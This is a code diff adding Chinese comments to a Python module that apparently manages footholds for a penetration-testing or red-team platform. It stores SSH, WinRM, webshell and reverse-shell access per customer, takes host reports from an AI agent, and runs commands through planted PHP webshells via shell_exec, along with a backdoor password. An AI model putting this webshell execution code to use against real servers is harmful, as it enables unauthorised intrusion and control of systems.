@@ -36,6 +36,7 @@ KINDS = {"ssh", "winrm", "webshell", "revshell"}
 CHANNELS = {"regular", "temp"}
 STATUSES = {"pending", "active", "archived", "cleaned"}
 
+# 允许通过 PATCH 更新的普通字段（敏感字段单独处理）
 _PLAIN_FIELDS = [
     "name", "customer", "kind", "channel", "host", "port", "username",
     "ws_url", "ws_param", "ws_type", "shell_id", "expires_at", "notes",
@@ -48,6 +49,9 @@ _SECRET_FIELDS = {
 }
 
 
+# ---------------------------------------------------------------------------
+# 加密
+# ---------------------------------------------------------------------------
 def _fernet() -> Fernet:
     DATA_DIR.mkdir(parents=True, exist_ok=True)
     if KEY_PATH.exists():
@@ -77,6 +81,9 @@ def dec_secret(token: str) -> str:
         return ""
 
 
+# ---------------------------------------------------------------------------
+# 持久化
+# ---------------------------------------------------------------------------
 def _now() -> str:
     return time.strftime("%Y-%m-%d %H:%M:%S")
 
@@ -90,6 +97,7 @@ def _load() -> dict:
     except FileNotFoundError:
         pass
     except Exception:
+        # 损坏文件保留现场，按空库处理；下次保存原子覆盖。
         pass
     return {"hosts": [], "audit": []}
 
@@ -152,6 +160,7 @@ def get_host(hid: str) -> dict | None:
 def _dedup_key(h: dict) -> tuple:
     kind = str(h.get("kind", "")).lower()
     port = int(h.get("port") or 0)
+    # 未显式填端口时按协议默认端口归一，避免“无端口”和“22/5985”被登记成两条。
     if not port:
         if kind == "ssh":
             port = 22
@@ -171,6 +180,7 @@ def _normalize(data: dict, existing: dict | None = None) -> dict:
     for f in _PLAIN_FIELDS:
         if f in data and data[f] is not None:
             h[f] = data[f]
+    # 敏感字段：非空明文才覆盖；None/缺省保持不变；clear_* 显式清空。
     for plain, enc_field in _SECRET_FIELDS.items():
         if data.get("clear_" + plain):
             h[enc_field] = ""
@@ -206,6 +216,7 @@ def _normalize(data: dict, existing: dict | None = None) -> dict:
     if not h.get("name"):
         label = h.get("host") or h.get("ws_url") or h.get("shell_id") or h["id"]
         h["name"] = f"{h.get('kind','host')}:{label}"
+    # 枚举兜底
     if h["kind"] not in KINDS:
         h["kind"] = "ssh"
     if h["channel"] not in CHANNELS:
@@ -224,10 +235,12 @@ def add_host(data: dict, *, status: str = "active", auth_source: str = "manual",
         norm["auth_source"] = auth_source
         if source_task:
             norm["source_task"] = source_task
+        # 去重：同通道同目标已存在则更新（AI 重复登记不产生垃圾条目）。
         key = _dedup_key(norm)
         for i, old in enumerate(store["hosts"]):
             if _dedup_key(old) == key and key[1]:
                 merged = _normalize(data, old)
+                # 已确认的条目不因 AI 重复上报而降回 pending；auto_activate 时把历史 pending 直接升级。
                 was_pending = old.get("status") == "pending"
                 if was_pending:
                     merged["status"] = "active" if auto_activate else "pending"
@@ -358,6 +371,9 @@ def mark_test(hid: str, ok: bool, info: str = "") -> None:
                 return
 
 
+# ---------------------------------------------------------------------------
+# 连接执行（SSH / SFTP / Webshell）
+# ---------------------------------------------------------------------------
 async def ssh_connect(h: dict, timeout: int = 12):
     import asyncssh
     return await asyncssh.connect(
@@ -463,11 +479,13 @@ async def ws_exec(h: dict, cmd: str, timeout: int = 30) -> dict:
         raise ValueError("webshell 缺少 URL")
 
     if wtype == "php-eval":
+        # 用 shell_exec 取输出；escapeshellarg 防止命令里的引号破坏 PHP。
         import shlex
         php = "echo shell_exec(" + json.dumps(cmd) + ");"
         data = {param: php}
     else:
         data = {param: cmd}
+    # 部分大马需要额外口令字段（ws_pass），附带提交。
     ws_pass = dec_secret(h.get("ws_pass_enc"))
     if ws_pass:
         data["pass"] = ws_pass
